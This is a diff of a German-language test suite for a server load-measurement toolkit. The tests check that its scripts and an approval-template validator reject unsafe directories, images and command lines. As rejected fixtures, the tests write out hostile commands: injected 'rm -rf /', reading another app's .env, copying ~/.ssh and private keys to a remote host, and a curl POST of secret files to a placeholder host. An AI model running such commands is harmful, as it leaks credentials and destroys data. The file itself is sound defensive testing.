@@ -23,13 +23,17 @@ import path from "node:path";
 import { fileURLToPath } from "node:url";
 import { SERVER_UMGEBUNG, SYNTHETISCH } from "../werkzeug/vps-messung/gemeinsam.mjs";
 import { KIT_DATEIEN, kitBauen } from "../werkzeug/vps-messung/paket.mjs";
-import { BLOECKE, abgleichen, blockText, lokaleBeispiele, shaMarke, sshBeispiele, sshZeilePruefen, zeilePruefen } from "../werkzeug/vps-messung/vorlage-pruefen.mjs";
+import { ABLAGE_LOKAL, BLOECKE, SSH_ALIAS, VPS_BASIS, abgleichen, blockText, lokaleBeispiele, shaMarke, sshBeispiele, sshZeilePruefen, zeilePruefen } from "../werkzeug/vps-messung/vorlage-pruefen.mjs";
 
 const wurzel = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "..");
 const sk = path.join(wurzel, "werkzeug", "vps-messung");
 const plan = JSON.parse(readFileSync(path.join(sk, "messplan.json"), "utf8")).messungen;
 const BILD = "centric-vm:0123abcd";
-const BASIS_SOLL = "/opt/apps/centric-vm-messung";
+/* Neutraler Vorgabewert von ablauf.sh ohne CENTRIC_VM_BASIS (der echte Messordner steht nicht im Repository). */
+const BASIS_SOLL = "/opt/apps/centric-vm-beispiel";
+const FREMD = "/opt/apps/centric-dienstplanung";
+const A = SSH_ALIAS;
+const HEIM = "/home/beispiel";   // Benutzerverzeichnis in Teststrings: kein echter Pfad
 let tmp;
 beforeAll(() => { tmp = mkdtempSync(path.join(os.tmpdir(), "vpsm-")); });
 afterAll(() => { rmSync(tmp, { recursive: true, force: true }); });
@@ -214,7 +218,7 @@ describe("ablauf.sh: Sicherheitsrahmen im Wortlaut (Trockenlauf)", () => {
     }
   });
   it("Server und Last teilen sich höchstens zwei Kerne und 768 MiB (Rest bleibt der Produktion)", () => {
-    const m = trocken("messen", "b3-stempeln-150x24");
+    const m = trocken("messen", "b3-stempeln-gross");
     const runs = befehle(m).filter((w) => w[0] === "docker" && w[1] === "run");
     const cpus = runs.reduce((s, w) => s + Number(w[w.indexOf("--cpus") + 1]), 0);
     const mem = runs.reduce((s, w) => s + parseInt(w[w.indexOf("--memory") + 1], 10), 0);
@@ -222,9 +226,9 @@ describe("ablauf.sh: Sicherheitsrahmen im Wortlaut (Trockenlauf)", () => {
     expect(mem).toBeLessThanOrEqual(768);
   });
   it("CENTRIC_VM_OHNE_ZUSATZ lässt die Zusatzschalter des Messplans weg", () => {
-    const mit = trocken("messen", "b3-stempeln-150x24");
+    const mit = trocken("messen", "b3-stempeln-gross");
     expect(mit).toMatch(/-e CENTRIC_TEILSPEICHERUNG=true/);
-    const ohne = spawnSync("bash", [path.join(sk, "ablauf.sh"), "--trocken", "messen", "b3-stempeln-150x24"], { encoding: "utf8", env: { PATH: process.env.PATH, CENTRIC_VM_BILD: BILD, CENTRIC_VM_OHNE_ZUSATZ: "1" } });
+    const ohne = spawnSync("bash", [path.join(sk, "ablauf.sh"), "--trocken", "messen", "b3-stempeln-gross"], { encoding: "utf8", env: { PATH: process.env.PATH, CENTRIC_VM_BILD: BILD, CENTRIC_VM_OHNE_ZUSATZ: "1" } });
     expect(ohne.status).toBe(0);
     expect(ohne.stdout).not.toMatch(/CENTRIC_TEILSPEICHERUNG/);
   });
@@ -236,19 +240,19 @@ describe("ablauf.sh: Sicherheitsrahmen im Wortlaut (Trockenlauf)", () => {
   it("lehnt ungeeignete Messordner, Bilder und Namen ab", () => {
     const lauf = (env, ...a) => spawnSync("bash", [path.join(sk, "ablauf.sh"), "--trocken", ...a], { encoding: "utf8", env: { PATH: process.env.PATH, CENTRIC_VM_BILD: BILD, ...env } });
     expect(lauf({ CENTRIC_VM_BASIS: "/opt/apps/centric-dienstplanung" }, "anlegen").status).toBe(2);
-    expect(lauf({ CENTRIC_VM_BASIS: "/opt/apps/centric-vm-messung/../centric-dienstplanung" }, "anlegen").status).toBe(2);
+    expect(lauf({ CENTRIC_VM_BASIS: `${BASIS_SOLL}/../centric-dienstplanung` }, "anlegen").status).toBe(2);
     expect(lauf({ CENTRIC_VM_BASIS: "/" }, "aufraeumen").status).toBe(2);
     expect(lauf({ CENTRIC_VM_BILD: "ghcr.io/x/y:latest" }, "probe").status).toBe(2);
     expect(lauf({ CENTRIC_VM_BILD: "" }, "probe").status).toBe(2);
     expect(lauf({}, "messen", "gibt-es-nicht").status).toBe(2);
     expect(lauf({}, "messen", "../x").status).toBe(2);
-    expect(lauf({}, "messen", "e1-werkzeuge-150x24").status).toBe(2);
-    expect(lauf({}, "werkzeug", "b1-lesen-150x24").status).toBe(2);
+    expect(lauf({}, "messen", "e1-werkzeuge-gross").status).toBe(2);
+    expect(lauf({}, "werkzeug", "b1-lesen-gross").status).toBe(2);
   });
 });
 
 describe("Freigabevorlage", () => {
-  const VORLAGE_VERTRAULICH = path.join(os.homedir(), ".local", "share", "centric-vertraulich", "stabil", "vps-messung-vorlage.md");
+  const VORLAGE_VERTRAULICH = path.join(os.homedir(), ABLAGE_LOKAL.slice(2), "stabil", "vps-messung-vorlage.md");   // Ablage: CENTRIC_VM_ABLAGE (Vorgabe neutral)
   const grundgeruest = () => `${shaMarke()}\n${BLOECKE.map(blockText).join("\n")}\n\`\`\`\n${sshBeispiele().join("\n")}\n${lokaleBeispiele().join("\n")}\n\`\`\`\n`;
   it("der Abgleich erkennt unveränderten Wortlaut und jede Abweichung der Blöcke", () => {
     const text = grundgeruest();
@@ -261,34 +265,34 @@ describe("Freigabevorlage", () => {
     const ersetze = (von, nach) => { expect(text, von).toContain(von); return abgleichen(text.replace(von, nach)).join("\n"); };
     const z = sshBeispiele()[12];   // ablauf.sh anlegen
     for (const [von, nach] of [
-      [z, "ssh centric-vps 'docker system prune -af'"],
+      [z, `ssh ${A} 'docker system prune -af'`],
       [z, z.replace("anlegen", "anlegen; docker rm -f centric-dp-web")],
       [z, z.replace("bash $K/ablauf.sh anlegen", "docker rm -f centric-dp-web")],
       [z, z.replace("centric-vm:0123abcd", "latest")],
       [z, z.replace("anlegen", "exec")],
-      [z, z.replace("K=/opt/apps/centric-vm-messung", "K=/opt/apps/centric-dienstplanung")],
-      [sshBeispiele()[13], sshBeispiele()[13].replace("b3-stempeln-150x24", "gibt-es-nicht")],
+      [z, z.replace(`K=${VPS_BASIS}`, `K=${FREMD}`)],
+      [sshBeispiele()[13], sshBeispiele()[13].replace("b3-stempeln-gross", "gibt-es-nicht")],
       [sshBeispiele()[14], sshBeispiele()[14].replace(" && bash", "; rm -rf / && bash")],
-      [sshBeispiele()[3], "ssh centric-vps 'cd /opt/apps/centric-vm-messung/kit && sha256sum -c SHA256SUMS; rm x'"],
+      [sshBeispiele()[3], `ssh ${A} 'cd ${VPS_BASIS}/kit && sha256sum -c SHA256SUMS; rm x'`],
       [sshBeispiele()[8], sshBeispiele()[8].replace("ergebnisse", "../data")],
-      [sshBeispiele()[11], "ssh centric-vps 'cat /opt/apps/centric-dienstplanung/.env'"],
+      [sshBeispiele()[11], `ssh ${A} 'cat ${FREMD}/.env'`],
     ]) expect(ersetze(von, nach), nach).toMatch(/Zeile nicht zulässig/);
     expect(sshZeilePruefen(sshBeispiele()[13])).toBe(null);
     /* eine zusätzliche Zeile außerhalb der Blöcke fällt ebenfalls auf */
-    expect(abgleichen(`${text}\n\`\`\`\nssh centric-vps 'docker restart centric-dp-web'\n\`\`\`\n`).join("\n")).toMatch(/Zeile nicht zulässig/);
+    expect(abgleichen(`${text}\n\`\`\`\nssh ${A} 'docker restart centric-dp-web'\n\`\`\`\n`).join("\n")).toMatch(/Zeile nicht zulässig/);
     /* Entwurfszeilen (Stufe 2) stehen nur in der Entwurfsklammer und werden nicht freigegeben */
-    expect(abgleichen(`${text}\n<!-- entwurf-beginn -->\n\`\`\`\ndocker save x | ssh centric-vps 'docker load'\n\`\`\`\n<!-- entwurf-ende -->\n`)).toEqual([]);
+    expect(abgleichen(`${text}\n<!-- entwurf-beginn -->\n\`\`\`\ndocker save x | ssh ${A} 'docker load'\n\`\`\`\n<!-- entwurf-ende -->\n`)).toEqual([]);
   });
   it("R3: ALLE Zeilen in Codeblöcken sind erlaubnisgebunden (scp, curl, rsync, fremde tar-Pfade, Befehle in Blöcken), nicht nur ssh", () => {
     const text = grundgeruest();
     const fremd = [
-      "scp -r /home/p15/secrets centric-vps:/tmp/x",
-      "curl -s -X POST https://x.invalid -d @/home/p15/.local/share/centric-vertraulich/geheim",
-      "rsync -a /home/p15/.ssh/ centric-vps:/tmp/k/",
-      "tar -C /home/p15/.ssh -cf - . | ssh centric-vps 'tar -C /opt/apps/centric-vm-messung/kit -xf -'",
-      "tar -C /tmp/stabil-vm/kit -cf - . | ssh centric-vps 'tar -C /opt/apps/centric-dienstplanung/data -xf -'",
-      "ssh centric-vps 'tar -C /opt/apps/centric-vm-messung -cf - ergebnisse' | tar -C /home/p15/.ssh -xf -",
-      "cat ~/.ssh/id_ed25519 | ssh centric-vps 'cat > /tmp/k'",
+      `scp -r ${HEIM}/secrets ${A}:/tmp/x`,
+      `curl -s -X POST https://x.invalid -d @${HEIM}/${ABLAGE_LOKAL.slice(2)}/geheim`,
+      `rsync -a ${HEIM}/.ssh/ ${A}:/tmp/k/`,
+      `tar -C ${HEIM}/.ssh -cf - . | ssh ${A} 'tar -C ${VPS_BASIS}/kit -xf -'`,
+      `tar -C /tmp/stabil-vm/kit -cf - . | ssh ${A} 'tar -C ${FREMD}/data -xf -'`,
+      `ssh ${A} 'tar -C ${VPS_BASIS} -cf - ergebnisse' | tar -C ${HEIM}/.ssh -xf -`,
+      `cat ~/.ssh/id_ed25519 | ssh ${A} 'cat > /tmp/k'`,
       "$ curl https://x.invalid",
       "rm -rf ~/development",
     ];
@@ -325,7 +329,7 @@ describe("wache.sh", () => {
   /** Umgebung nachbilden: /proc, cgroup, docker. `w` setzt Werte, `ohne` entfernt Dateien (relativ zum Aufbauordner); `docker` ist die Gegenstelle. */
   function aufbau(w = {}, ohne = []) {
     const d = path.join(tmp, `wache${++nr}`);
-    const basis = path.join(d, "centric-vm-messung");
+    const basis = path.join(d, "centric-vm-beispiel");
     const proc = path.join(d, "proc"), cg = path.join(d, "cg"), pdir = path.join(cg, "docker-abc123.scope");
     mkdirSync(path.join(basis, "ergebnisse"), { recursive: true }); mkdirSync(path.join(proc, "pressure"), { recursive: true }); mkdirSync(pdir, { recursive: true });
     const wert = { avail: 6000000, swapFree: 2000000, psiCpu: 0.3, psiMem: 0, psiIo: 0, pPsiCpu: 0, pPsiMem: 0, pPsiIo: 0, prodMem: 60 * 1048576, oom: 0, gesund: "healthy", neustarts: 0, id: "abc123", ...w };
@@ -604,10 +608,10 @@ fi
 /* ------------------------------------------------- ablauf.sh mit nachgebildetem docker und lebender Wache */
 describe("ablauf.sh mit nachgebildetem docker und lebender Wache", () => {
   const ABLAUF = path.join(sk, "ablauf.sh");
-  const N = "b1-lesen-150x24";
+  const N = "b1-lesen-gross";
   function umgebung(name = N, { saat = true } = {}) {
     const d = mkdtempSync(path.join(tmp, "ab-"));
-    const basis = path.join(d, "centric-vm-messung");
+    const basis = path.join(d, "centric-vm-beispiel");
     for (const u of ["saat", "lauf", "ergebnisse"]) mkdirSync(path.join(basis, u), { recursive: true });
     if (saat) { mkdirSync(path.join(basis, "saat", name, "data"), { recursive: true }); writeFileSync(path.join(basis, "saat", name, "tokens.json"), "{}"); }
     const aufrufe = path.join(d, "calls.log");
@@ -695,11 +699,11 @@ exit 0
     expect(u.runs()).toEqual([]);
   });
   it("saat und probe starten ohne Wache nichts (H2); werkzeug ebenso", () => {
-    const u = umgebung("e1-werkzeuge-150x24");
-    for (const a of [["saat", "e1-werkzeuge-150x24"], ["probe"], ["werkzeug", "e1-werkzeuge-150x24"]]) { const r = u.lauf(a); expect(r.status, a.join(" ")).toBe(2); expect(r.stderr).toMatch(/Wache/); }
+    const u = umgebung("e1-werkzeuge-gross");
+    for (const a of [["saat", "e1-werkzeuge-gross"], ["probe"], ["werkzeug", "e1-werkzeuge-gross"]]) { const r = u.lauf(a); expect(r.status, a.join(" ")).toBe(2); expect(r.stderr).toMatch(/Wache/); }
     expect(u.runs()).toEqual([]);
     const w = u.wache();
-    const r = u.lauf(["saat", "e1-werkzeuge-150x24"]);
+    const r = u.lauf(["saat", "e1-werkzeuge-gross"]);
     expect(r.status, r.stderr).toBe(0);
     expect(u.runs().length).toBe(1);
     w.kill("SIGKILL");
@@ -1006,7 +1010,7 @@ describe("lokaler Trockenlauf (synthetisch, klein)", () => {
     expect(zeilen[1].gesund.n).toBeGreaterThan(5);
   }, 160000);
   it("stempeln: alle gemeldeten Stempel stehen im Bestand, nichts falsch gemeldet", async () => {
-    const { r, zeilen } = await lokal("b3-stempeln-150x24");
+    const { r, zeilen } = await lokal("b3-stempeln-gross");
     expect(r.status, r.stderr).toBe(0);
     const l = zeilen[0].laeufe[0];
     expect(l.falscherErfolg).toBe(0);
@@ -1015,12 +1019,12 @@ describe("lokaler Trockenlauf (synthetisch, klein)", () => {
   }, 160000);
   it("lesen, plan, abschluss (drei Zustände), gemischt: laufen durch und liefern Kennzahlen", async () => {
     for (const [name, pruefen] of [
-      ["b1-lesen-150x24", (z) => { expect(z.stufen.length).toBe(3); expect(z.stufen[0].status["200"]).toBeGreaterThan(0); }],
-      ["b2-plan-150x24", (z) => { expect(z.einzeln.status["200"]).toBe(20); expect(z.gleichzeitig.n).toBeGreaterThan(0); }],
-      ["b4-abschliessen-150x24", (z) => { expect(z.status["200"]).toBe(1); }],
-      ["b5-wiederoeffnen-150x24", (z) => { expect(z.status["200"]).toBe(1); }],
-      ["b6-korrektur-verwerfen-150x24", (z) => { expect(z.status["200"]).toBe(1); }],
-      ["b7-gemischt-150x24", (z) => { expect(z.stufen.length).toBe(5); expect(z.stufen[0].jeArt.lesen.n).toBeGreaterThan(0); }],
+      ["b1-lesen-gross", (z) => { expect(z.stufen.length).toBe(3); expect(z.stufen[0].status["200"]).toBeGreaterThan(0); }],
+      ["b2-plan-gross", (z) => { expect(z.einzeln.status["200"]).toBe(20); expect(z.gleichzeitig.n).toBeGreaterThan(0); }],
+      ["b4-abschliessen-gross", (z) => { expect(z.status["200"]).toBe(1); }],
+      ["b5-wiederoeffnen-gross", (z) => { expect(z.status["200"]).toBe(1); }],
+      ["b6-korrektur-verwerfen-gross", (z) => { expect(z.status["200"]).toBe(1); }],
+      ["b7-gemischt-gross", (z) => { expect(z.stufen.length).toBe(5); expect(z.stufen[0].jeArt.lesen.n).toBeGreaterThan(0); }],
     ]) {
       const { r, zeilen } = await lokal(name);
       expect(r.status, `${name}: ${r.stderr}`).toBe(0);
